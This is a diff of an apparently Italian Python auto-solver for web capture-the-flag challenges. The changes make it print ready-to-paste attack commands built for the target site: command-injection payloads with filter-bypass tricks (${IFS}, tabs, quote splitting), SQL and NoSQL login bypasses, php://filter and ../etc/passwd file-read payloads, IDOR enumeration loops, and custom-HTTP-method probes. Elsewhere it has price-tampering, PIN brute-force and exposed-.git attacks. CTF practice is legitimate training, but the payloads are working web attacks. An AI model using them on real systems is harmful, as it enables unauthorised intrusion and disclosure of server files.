@@ -462,8 +462,8 @@ def inventory(pages):
 
 def _js_endpoints(body, page_url, host, params, forms):
     """Estrae endpoint chiamati da JS/HTML (fetch, $.post/$.get/$.ajax, XHR.open) coi
-    nomi dei parametri: molte challenge nascondono la vera API nel .js (es. TIMP ->
-    POST /handler.php {cmd}). Li aggiunge come form POST o come parametri GET."""
+    nomi dei parametri: molte challenge nascondono la vera API nel .js (es. un
+    POST /handler.php con un campo). Li aggiunge come form POST o come parametri GET."""
     pats = [
         r'''\.(?:post|get)\(\s*["']([^"']+)["']\s*,\s*\{([^}]*)\}''',      # $.post('/x',{k:v})
         r'''url\s*:\s*["']([^"']+)["'][^}]*?data\s*:\s*\{([^}]*)\}''',       # $.ajax({url,data})
@@ -1428,7 +1428,7 @@ def attack_signed_cookie(start, got):
 
 def attack_pin(start, inv, got):
     """PIN/codice corto verificato con l'operatore 'in' (sottostringa): invia TUTTI
-    i codici concatenati, cosi' uno qualsiasi combacia. Tipologia: Pincode.
+    i codici concatenati, cosi' uno qualsiasi combacia. Tipologia: brute-force di un PIN.
     Scatta solo su form con UN solo campo (testo/numero), come ultima risorsa."""
     grab = _grab(got)
     for f in inv["forms"]:
@@ -1810,8 +1810,7 @@ def _juggle_variants(form):
 def attack_type_juggle(start, inv, got):
     """Confusione di tipo: password[] (PHP, strcmp torna 0 con un array) e
     campo[$ne]= (NoSQL, match di tutto). Param GET: operatori Mongo iniettati
-    (filter[$ne]=, filter[$eq]=valore). Tipologie: 'ennesimo login bypass',
-    BibboDB, Gabibbo Kontakte."""
+    (filter[$ne]=, filter[$eq]=valore). Tipologia: login bypass per confusione di tipo."""
     grab = _grab(got)
     for f in inv["forms"]:
         for data in _juggle_variants(f):
@@ -1825,7 +1824,7 @@ def attack_type_juggle(start, inv, got):
                 return got
     for (bu, k), v in list(inv["params"].items()):
         pairs = [(k + "[$ne]", ""), (k + "[$gt]", "")]
-        # $eq col valore corrente (bypassa una blacklist sul nome esatto, es. BibboDB)
+        # $eq col valore corrente (bypassa una blacklist sul nome esatto)
         # e con categorie sensibili tipiche (il nome spesso non e' linkato: viene dalla consegna)
         for sv in dict.fromkeys([v] + list(_NOSQL_VALS)):
             if sv:
@@ -1849,11 +1848,11 @@ def attack_type_juggle(start, inv, got):
 
 def _candidate_values(pages):
     """Valori 'nascosti' presenti nel sorgente: value/testo delle <option> e frasi
-    quotate (es. case 'pretty please' di uno switch). Frasi con spazio per prime."""
+    quotate (es. un valore atteso da un case/switch). Frasi con spazio per prime."""
     opt, phrase = [], []
     for p in pages:
         # il sorgente mostrato in pagina e' spesso HTML-escaped (&nbsp; &lt; &#39;):
-        # de-escape e normalizza lo spazio insecabile, cosi' "case 'pretty please'" emerge
+        # de-escape e normalizza lo spazio insecabile, cosi' un "case '...'" emerge
         b = html.unescape(p["body"]).replace("\xa0", " ")
         opt += re.findall(r'<option[^>]*\bvalue=["\']([^"\']+)["\']', b, re.I)
         opt += [m.strip() for m in re.findall(r'<option[^>]*>([^<]{1,40})</option>', b, re.I)]
@@ -1868,8 +1867,7 @@ def _candidate_values(pages):
 
 def attack_force_values(start, inv, pages, got):
     """Forza nei campi testo/select un valore NON offerto dall'interfaccia ma
-    presente nel sorgente (opzione nascosta, ramo di uno switch). Tipologie:
-    'Pretty please', 'Gabibbo Says'."""
+    presente nel sorgente (opzione nascosta, ramo di uno switch)."""
     grab = _grab(got)
     cands = _candidate_values(pages)
     if not cands:
@@ -1891,7 +1889,7 @@ def attack_force_values(start, inv, pages, got):
 def attack_tamper(start, inv, got):
     """Manomette i campi hidden di un form verso privilegi/prezzi vantaggiosi e
     rinvia: prezzo/costo->0, admin->1, ruolo->admin, saldo->grande. Tipologia
-    shop / price tampering (Flags shop: compri l'item caro con costo=0)."""
+    shop / price tampering (compri un item caro con costo/prezzo = 0)."""
     grab = _grab(got)
     for f in inv["forms"]:
         base = {n: val for n, ty, val in f["fields"] if ty not in _SKIP_FIELD}
@@ -2002,7 +2000,7 @@ def _raw(url):
 def attack_git(start, got):
     """Repo .git esposto (dumb http): legge logs/HEAD, scarica gli oggetti (zlib),
     cammina i tree e cerca la flag anche nei file CANCELLATI dalla history.
-    Tipologia git disclosure (iForgot)."""
+    Tipologia: git disclosure (.git esposto)."""
     grab = _grab(got)
     sp = urllib.parse.urlsplit(start)
     base = f"{sp.scheme}://{sp.netloc}/.git/"
@@ -2340,7 +2338,10 @@ def _auto_solve(start, inv, pages, got):
                      ("PIN: invio di tutti i codici (campo singolo)",
                       lambda: attack_pin(start, inv, got)),
                      ("timing attack (confronto char-by-char)",
-                      lambda: attack_timing(start, inv, got))):
+                      lambda: attack_timing(start, inv, got)),
+                     ("metodi HTTP custom (OPTIONS + metodo 'FLAG')",
+                      lambda: _try_methods(f"{urllib.parse.urlsplit(start).scheme}://"
+                                           f"{urllib.parse.urlsplit(start).netloc}/", got))):
         vprint(f"  . {name} ...")
         n0 = len(TRACE)
         fn()
@@ -2527,7 +2528,7 @@ SQLI = [
 
 
 def t_sqli(url=None, data=None):
-    """SQL injection: auth bypass, union, time-based (Basic SQLi, Flags shop)."""
+    """SQL injection: auth bypass, union, time-based."""
     url = url if url is not None else ask("URL (auto-FUZZ sui parametri, o metti FUZZ): ")
     data = data if data is not None else ask("POST data con FUZZ (vuoto = GET): ")
     base = None
@@ -2649,7 +2650,7 @@ def t_csrf(url=None, data=None):
 
 
 def t_bruteforce(url=None, uf=None, pf=None):
-    """Brute force login: dizionario o PIN numerico (Pincode, Password Changer)."""
+    """Brute force login: dizionario o PIN numerico."""
     url = url if url is not None else ask("Login URL: ")
     uf = uf if uf is not None else (ask("Campo username [username]: ") or "username")
     pf = pf if pf is not None else (ask("Campo password [password]: ") or "password")
@@ -2913,7 +2914,7 @@ def t_spider(url=None, maxp=None):
 
 def t_req(method=None, url=None, data=None):
     """Replay/tamper: invia una richiesta con metodo, header, cookie e body a scelta
-    (logica di prezzo/ruolo: Flags shop, virtualBank, NFT gallery)."""
+    (logica di prezzo/ruolo in app tipo shop/banca)."""
     method = (method if method is not None else (ask("Metodo [GET]: ") or "GET")).upper()
     url = url if url is not None else ask("URL: ")
     data = data if data is not None else ask("Body (k=v&k2=v2, vuoto = nessuno): ")
@@ -3125,30 +3126,71 @@ def _try_methods(base, got):
 
 
 def _precooked(start, inv, pages):
-    """Comandi SU MISURA costruiti SOLO dai reperti reali di QUESTO sito (action e nomi
-    campo veri, parametri visti, endpoint id-based visti). Nessun nome di altra challenge."""
+    """Comandi CONCRETI, gia' compilati per QUESTO sito (action e nomi campo veri,
+    parametri e endpoint id reali, payload gia' scritti coi bypass). Nessun FUZZ da
+    sostituire, nessun nome di altra challenge. -> [(intestazione, [righe]), ...].
+    La famiglia di payload e' scelta dal sink letto nel sorgente e dal nome del campo."""
     sp = urllib.parse.urlsplit(start)
     base = f"{sp.scheme}://{sp.netloc}/"
-    out = []
-    for f in inv["forms"][:3]:
-        flds = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD and n]
-        if flds:
-            probe = "&".join(f"{n}=FUZZ" for n in flds)
-            out.append(f"    $ curl -s '{f['action']}' --data '{probe}'"
-                       f"      (campi reali: {', '.join(flds)}; sostituisci FUZZ col payload)")
+    labels = set(_scan_source(SRC_FOUND)) if SRC_FOUND else set()
+    rce = any("RCE" in L for L in labels)
+    sqll = any(L.startswith("SQL") for L in labels)
+    sects = []
+
+    for f in inv["forms"][:2]:
+        act = f["action"]
+        txt = [n for n, ty, _ in f["fields"] if ty in ("text", "email", "search", "password", "") and n]
+        haspw = any(ty == "password" for _, ty, _ in f["fields"])
+        if not txt:
+            continue
+        fld = next((n for n in txt if _CMDI_FIELD.search(n)), txt[0])
+        rest = "".join(f" --data-urlencode '{n}=x'" for n in txt if n != fld)   # riempi gli altri campi
+
+        def c(pl):
+            return f"    curl -s '{act}' --data-urlencode {pl}{rest}"
+
+        exec_like = rce or bool(_CMDI_FIELD.search(fld))
+        sql_like = sqll or haspw
+        if exec_like:
+            sects.append((f"campo '{fld}' sembra ESEGUIRE comandi (command injection):", [
+                c(f"'{fld}=;cat /flag* 2>/dev/null;/getflag;/readflag'") + "   # file + eseguibili",
+                c(rf"$'{fld}=cat\t/flag*'") + "            # TAB al posto dello spazio (se blocca gli spazi)",
+                c(f"'{fld}=cat${{IFS}}/flag*'") + "       # ${IFS} al posto dello spazio",
+                c(rf"""$'{fld}=cat\t/fl\'a\'g.txt'""") + "   # apici: se blocca la parola 'flag'",
+                "    # se l'output e' TRONCATO, leggilo a finestre e ricomponi (N = lunghezza osservata):",
+                f"    N=10; for i in $(seq 0 12); do curl -s '{act}' --data-urlencode "
+                f"$'{fld}=cut\\t-c'$((i*N+1))-$((i*N+N))$'\\t/flag.txt'{rest}; echo; done",
+            ]))
+        if sql_like:
+            rows = [c(f"\"{fld}=admin'-- -\"") + "            # bypass login",
+                    c(f"\"{fld}=' OR '1'='1' -- -\"")]
+            if haspw:
+                rows.append(c(f"'{fld}[$ne]='") + "               # NoSQL $ne (se e' Mongo/JSON)")
+            sects.append((f"campo '{fld}' -> SQL injection:", rows))
+        if not exec_like and not sql_like:
+            sects.append((f"campo '{fld}' -> le due classi piu' comuni:", [
+                c(f"\"{fld}=admin'-- -\"") + "            # SQLi login bypass",
+                c(f"'{fld}=;cat /flag*;/getflag'") + "    # command injection",
+            ]))
+
     for k in sorted({k for _, k in inv["params"]}):
-        out.append(f"    $ curl -s '{base}?{k}=php://filter/convert.base64-encode/resource=index.php'"
-                   f" | base64 -d      (se ?{k}= e' una LFI, leggi il sorgente server-side)")
-    # endpoint id-based REALMENTE presenti nelle pagine
-    for p in (pages or []):
-        for m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I):
-            mu = urllib.parse.urljoin(p["url"], m)
-            if urllib.parse.urlsplit(mu).netloc == sp.netloc and re.search(r'/\d+(?:$|[?/])', mu):
-                ep = re.sub(r'/\d+(?=$|[?/])', "/", mu).rstrip("/") + "/"
-                out.append(f"    $ for i in $(seq 0 50); do curl -s '{ep}'$i; done"
-                           f" | grep -aoE 'flag\\{{[^}}]*\\}}'      (IDOR su endpoint reale)")
-                break
-    return out
+        sects.append((f"parametro ?{k}= -> file inclusion / path traversal:", [
+            f"    curl -s '{base}?{k}=php://filter/convert.base64-encode/resource=index.php' | base64 -d"
+            "   # sorgente server-side",
+            f"    curl -s --path-as-is '{base}?{k}=../../../../etc/passwd'                           # traversal",
+            f"    curl -s '{base}?{k}=../../../../flag.txt' ; curl -s '{base}?{k}=/flag'             # flag",
+        ]))
+
+    for p in (pages or []):                              # endpoint id-based REALE -> IDOR
+        hit = next((re.sub(r'/\d+(?=$|[?/])', "/", urllib.parse.urljoin(p["url"], m)).rstrip("/") + "/"
+                    for m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I)
+                    if urllib.parse.urlsplit(urllib.parse.urljoin(p["url"], m)).netloc == sp.netloc
+                    and re.search(r'/\d+(?:$|[?/])', urllib.parse.urljoin(p["url"], m))), None)
+        if hit:
+            sects.append((f"endpoint id-based reale {hit}<id> -> IDOR:", [
+                f"    for i in $(seq 0 50); do curl -s '{hit}'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'"]))
+            break
+    return sects
 
 
 def _deep_analysis(start, pages, inv, got):
@@ -3160,19 +3202,23 @@ def _deep_analysis(start, pages, inv, got):
     if got:
         return got
     if SRC_FOUND:
+        print("\n  [1] SORGENTE LETTO — righe che contano (dalla piu' utile):")
         _print_source(_scan_source(SRC_FOUND), SRC_FOUND)
-        for u, txt in list(SRC_FOUND.items())[:2]:   # il codice, per lettura passo-passo
-            body = txt.strip()
-            print(f"\n  --- sorgente {u} (primi 1800 char) ---")
-            print("  " + body[:1800].replace("\n", "\n  "))
+        u, txt = next(iter(SRC_FOUND.items()))        # estratto breve del 1o file
+        print(f"\n  estratto di {u}:")
+        print("  | " + txt.strip()[:900].replace("\n", "\n  | "))
     else:
-        print("\n  nessun sorgente esposto: prova  ?source / .bak / .git , oppure "
-              "php://filter su un parametro ?page=/?file= (vedi comandi sotto).")
-    pc = _precooked(start, inv, pages)
-    if pc:
-        print("\n  COMANDI SU MISURA (solo reperti di QUESTO sito):")
-        for line in pc:
-            print(line)
+        print("\n  [1] nessun sorgente esposto (provati ?source / .bak / .phps).")
+        if inv["params"]:
+            print("      c'e' un parametro: leggi il sorgente server-side con php://filter (sotto).")
+    sects = _precooked(start, inv, pages)
+    if sects:
+        print("\n  [2] COMANDI PRONTI (copia-incolla, gia' compilati — niente da sostituire):")
+        for header, lines in sects:
+            print(f"\n   # {header}")
+            for ln in lines:
+                print(ln)
+    print()
     return got
 
 
@@ -3323,7 +3369,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
         # riforgialo ad admin con la STESSA codifica (il solver lo prova gia' da solo).
         term.append("se l'invio redirige a  ...?token=<base64/hex>  del tuo input -> "
                     "ricodifica 'admin' allo stesso modo:  printf admin | base64  ->  &token=...")
-        if not term:                              # form di solo invio (es. Gabibbo Says)
+        if not term:                              # form di solo invio (nessun campo da compilare)
             term.append(f"curl -i -X {f['method']} '{f['action']}'   "
                         "(invia il form; aggiungi i dati chiesti dalla consegna, es. --data 'k=v')")
         chrome.append("Network: tasto destro sulla richiesta -> 'Edit and Resend' (o 'Copy as cURL')")
@@ -3356,8 +3402,9 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
     _fields = [n for f in inv["forms"] for n, _, _ in f["fields"] if n]
     _tok = _pow_token(_txt)
     _has_pow = bool(_tok) or any(re.search(r'(?i)(pow|proof|nonce|hashcash)', n) for n in _fields)
-    _oob = _oob_signal(_txt) or any(re.search(r'(?i)(^url$|link|callback|website|^cv$)', n)
-                                    for n in _fields)
+    # OOB solo se c'e' un CAMPO dove mettere un URL (evidenza strutturale): lo scan del
+    # testo pagina dava troppi falsi positivi (una parola 'bot'/'report' qualsiasi).
+    _oob = any(re.search(r'(?i)(^url$|link|callback|website|^cv$|webhook|site)', n) for n in _fields)
     if _money or _has_pow or _oob:
         steps = []
         if _money:
@@ -3397,7 +3444,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                           + ("" if sch else " (non riconosciuto)"))
             return got
 
-        alts.insert(0, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
+        alts.insert(1, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
             "steps": steps, "term": [], "py": [], "chrome": [], "run": _gate_run})
 
     if inv["params"]:
@@ -3408,7 +3455,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
         term = [
             f"./solver sqli '{bu}?{k}=1'                      (SQLi automatica sul parametro)",
             f"curl -s '{bu}?{k}=;id'                          (command injection)",
-            f"curl -s '{bu}?{k}=-3'                           (indice negativo: Gabibbo's friend)",
+            f"curl -s '{bu}?{k}=-3'                           (indice negativo: off-by-one / wrap-around)",
             f"curl -s '{bu}?{k}[$ne]='  o  '{bu}?{k}[$eq]=secret'   (NoSQL)",
             f"curl -s '{bu}?{k}=%7B%7B7*7%7D%7D'              (SSTI: se stampa 49)",
             "--- LFI / file disclosure ---",
@@ -3456,16 +3503,6 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             "chrome": ["jwt.io: incolla il token, cambia i claim (is_admin:true, role:admin)",
                        "Application -> Cookies: rimetti il token modificato, poi F5"]})
 
-    alts.append({"t": "Metodo HTTP / header della risposta",
-        "term": [f"curl -i '{base}'                 (leggi TUTTI gli header)",
-                 f"curl -i -X FLAG '{base}'          (metodo HTTP custom: a volte sblocca la flag)",
-                 f"curl -i -X OPTIONS '{base}'       (metodi permessi)"],
-        "py": ["import urllib.request as U",
-               f"r = U.urlopen(U.Request('{base}', method='FLAG'))   # metodo custom",
-               "print(r.status); print(r.read().decode())"],
-        "run": lambda got: _try_methods(base, got),
-        "chrome": ["Network: clic sulla richiesta -> 'Response Headers'",
-                   "Network: 'Edit and Resend' e cambia il Method"]})
     alts.append({"t": "Link e file nascosti (sorgenti, backup, .git)",
         "term": [f"./solver spider '{url}'",
                  f"curl -s '{base}robots.txt'   e apri i path elencati",
